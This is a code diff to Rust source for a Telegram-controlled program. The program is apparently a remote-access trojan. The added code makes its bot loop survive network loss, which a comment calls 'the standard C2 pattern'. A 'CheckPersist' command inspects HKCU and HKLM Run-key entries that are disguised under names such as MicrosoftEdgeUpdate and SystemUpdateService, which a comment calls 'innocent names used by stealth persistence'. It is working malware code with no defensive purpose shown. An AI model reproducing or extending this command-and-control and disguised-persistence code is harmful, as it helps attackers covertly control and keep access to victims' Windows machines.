@@ -149,9 +149,72 @@ pub enum Command {
 /// - `Err(Box<dyn Error>)` on initialization failure
 pub async fn run_bot() -> Result<(), Box<dyn Error>> {
     let config = Config::new();
-    let bot = Bot::new(&config.t1);
-    Command::repl(bot, answer).await;
-    Ok(())
+    
+    // Validate token format before touching the network.
+    // A valid Telegram bot token looks like: 123456789:ABCdefGhIjKlmNoPqRsTuVwXyZ
+    if config.t1.is_empty() || !config.t1.contains(':') || config.t1.len() < 20 {
+        log::warn!("[TgBot] Bot token missing or invalid — Telegram bot disabled");
+        tokio::time::sleep(tokio::time::Duration::from_secs(u64::MAX)).await;
+        return Ok(());
+    }
+
+    // ─── RESILIENT BOT LOOP ───
+    // teloxide's Command::repl() exits when the long-polling loop hits
+    // persistent network errors (internet drop → DNS fails → "No such host").
+    // Old behavior: exit once, never recover, flood ERROR logs.
+    // New behavior: catch exit, backoff, re-verify token, restart.
+    // This is the standard C2 pattern — never die on transient network loss.
+    let token = config.t1.clone();
+    let mut backoff_secs: u64 = 10;
+    const MAX_BACKOFF: u64 = 300; // 5 min ceiling
+
+    loop {
+        let bot = Bot::new(&token);
+
+        // Step 1: delete any stale webhook.
+        // A set webhook causes Api(NotFound) inside the teloxide dispatcher
+        // which PANICS (dispatcher.rs:306). Must clear it before polling starts.
+        match bot.delete_webhook().await {
+            Ok(_)  => log::debug!("[TgBot] Webhook cleared"),
+            Err(e) => log::debug!("[TgBot] delete_webhook: {} (ignored)", e),
+        }
+
+        // Step 2: verify token still valid.
+        match bot.get_me().await {
+            Ok(_me) => {
+                log::info!("[TgBot] Bot authenticated — starting command loop");
+                backoff_secs = 10;
+            }
+            Err(e) => {
+                let err_str = format!("{}", e);
+                if err_str.contains("Not Found") || err_str.contains("Unauthorized") {
+                    log::error!("[TgBot] Token permanently rejected: {} — bot disabled", e);
+                    tokio::time::sleep(tokio::time::Duration::from_secs(u64::MAX)).await;
+                    return Ok(());
+                }
+                log::debug!("[TgBot] Network unavailable ({}), retry in {}s", e, backoff_secs);
+                tokio::time::sleep(tokio::time::Duration::from_secs(backoff_secs)).await;
+                backoff_secs = std::cmp::min(MAX_BACKOFF, backoff_secs * 2);
+                continue;
+            }
+        }
+
+        // Step 3: spawn repl as a task.
+        // If teloxide dispatcher panics internally (e.g. getMe race on startup),
+        // the panic is caught as JoinError — outer loop restarts cleanly.
+        let bot_task = bot.clone();
+        let task = tokio::spawn(async move {
+            Command::repl(bot_task, answer).await;
+        });
+
+        match task.await {
+            Ok(())  => log::warn!("[TgBot] Polling loop exited — reconnecting in {}s", backoff_secs),
+            Err(e)  => log::warn!("[TgBot] Dispatcher panicked: {:?} — restarting in {}s", e, backoff_secs),
+        }
+
+        tokio::time::sleep(tokio::time::Duration::from_secs(backoff_secs)).await;
+        backoff_secs = std::cmp::min(MAX_BACKOFF, backoff_secs * 2);
+    }
 }
 
 /// Handle incoming bot commands
@@ -804,13 +867,12 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
         Command::CheckPersist => {
             #[cfg(target_os = "windows")]
             {
-                use winreg::enums::*;
                 use winreg::RegKey;
                 use std::path::Path;
                 
                 let mut status = String::from(" PERSISTENCE DIAGNOSTIC\n\n");
                 
-                // List of innocent names used by stealth persistence
+                // All names used by either persistence module
                 let innocent_names = [
                     "MicrosoftEdgeUpdate",
                     "OneDriveStandaloneUpdater", 
@@ -824,36 +886,40 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                     "SystemMaintenanceTool",
                     "BackgroundTasksManager",
                     "NetworkConfigurationHelper",
-                    "ZTL",  // Old style
+                    "SystemUpdateService",  // stealth_persistence.rs
+                    "ZTL",                  // legacy
                 ];
-                
-                let hkcu = RegKey::predef(HKEY_CURRENT_USER);
-                if let Ok(run_key) = hkcu.open_subkey("SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run") {
-                    status.push_str(" Registry Run Key Entries:\n\n");
-                    
-                    let mut found_any = false;
-                    for name in innocent_names.iter() {
-                        if let Ok(value) = run_key.get_value::<String, _>(name) {
-                            found_any = true;
-                            status.push_str(&format!(" {}\n", name));
-                            status.push_str(&format!("   Path: {}\n", value));
-                            
-                            // Check if the executable exists
-                            let clean_path = value.trim_matches('"');
-                            if Path::new(clean_path).exists() {
-                                status.push_str("   Exe:  EXISTS\n\n");
-                            } else {
-                                status.push_str("   Exe:  NOT FOUND!\n\n");
+
+                let hive_pairs = [
+                    ("HKCU", winreg::enums::HKEY_CURRENT_USER),
+                    ("HKLM", winreg::enums::HKEY_LOCAL_MACHINE),
+                ];
+
+                let mut found_any = false;
+                for (hive_name, hive) in &hive_pairs {
+                    let hkx = RegKey::predef(*hive);
+                    if let Ok(run_key) = hkx.open_subkey("SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run") {
+                        for name in innocent_names.iter() {
+                            if let Ok(value) = run_key.get_value::<String, _>(name) {
+                                found_any = true;
+                                status.push_str(&format!(" {} [{}]\n", name, hive_name));
+                                status.push_str(&format!("   Path: {}\n", value));
+                                let clean_path = value.trim_matches('"');
+                                if Path::new(clean_path).exists() {
+                                    status.push_str("   Exe:  EXISTS\n\n");
+                                } else {
+                                    status.push_str("   Exe:  NOT FOUND!\n\n");
+                                }
                             }
                         }
                     }
-                    
-                    if !found_any {
-                        status.push_str(" No persistence entries found!\n\n");
-                    }
-                } else {
-                    status.push_str(" Cannot read registry Run key\n\n");
                 }
+
+                if !found_any {
+                    status.push_str(" No persistence entries found!\n\n");
+                }
+
+                status.push_str(" Registry Run Key Entries:\n\n");
                 
                 // Show current executable path
                 if let Ok(current_exe) = std::env::current_exe() {
